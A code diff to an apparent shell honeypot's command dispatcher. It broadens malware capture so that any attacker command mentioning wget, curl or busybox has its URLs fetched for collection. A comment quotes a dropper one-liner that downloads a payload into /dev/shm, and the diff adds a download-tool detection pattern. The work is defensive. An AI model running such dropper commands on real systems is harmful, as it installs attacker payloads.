@@ -67,10 +67,13 @@ public class CommandDispatcher {
             line = line.substring(5).trim();
         }
 
-        // Fetch malware for wget/curl
-        if (malwareFetcher != null && (line.startsWith("wget ") || line.startsWith("curl "))) {
-            String url = extractUrl(line);
-            if (url != null) {
+        // Fetch malware referenced by download tools. Real droppers hide the
+        // download inside compound commands and wrappers, e.g.
+        //   cd /dev/shm && nohup sh -c 'wget -q -O /dev/shm/hog http://.../h'
+        // so scan the whole segment for URLs whenever wget/curl is mentioned
+        // anywhere, instead of only matching lines that *start* with wget/curl.
+        if (malwareFetcher != null && DL_CMD.matcher(line).find()) {
+            for (String url : extractUrls(line)) {
                 malwareFetcher.fetchAsync(url, ctx.getClientIp());
             }
         }
@@ -199,6 +202,25 @@ public class CommandDispatcher {
             }
         }
         return null;
+    }
+
+    /** wget/curl/busybox-wget mentioned anywhere in the command. */
+    private static final Pattern DL_CMD =
+            Pattern.compile("(^|\\s|[\\'\"])(wget|curl|busybox)(\\s|[\\'\"]|$)");
+
+    private static final Pattern URL_PATTERN =
+            Pattern.compile("https?://[A-Za-z0-9._~:/?#@!$&()*+,;=%\\[\\]-]+");
+
+    /** All URLs in the line, quotes and trailing punctuation stripped. */
+    static List<String> extractUrls(String line) {
+        List<String> urls = new ArrayList<>();
+        if (line == null) return urls;
+        Matcher m = URL_PATTERN.matcher(line);
+        while (m.find()) {
+            String u = m.group().replaceAll("['\")\\\\.,;]+$", "");
+            if (!u.isEmpty() && !urls.contains(u)) urls.add(u);
+        }
+        return urls;
     }
 
     private String cmdCd(String[] args, ShellContext ctx) {
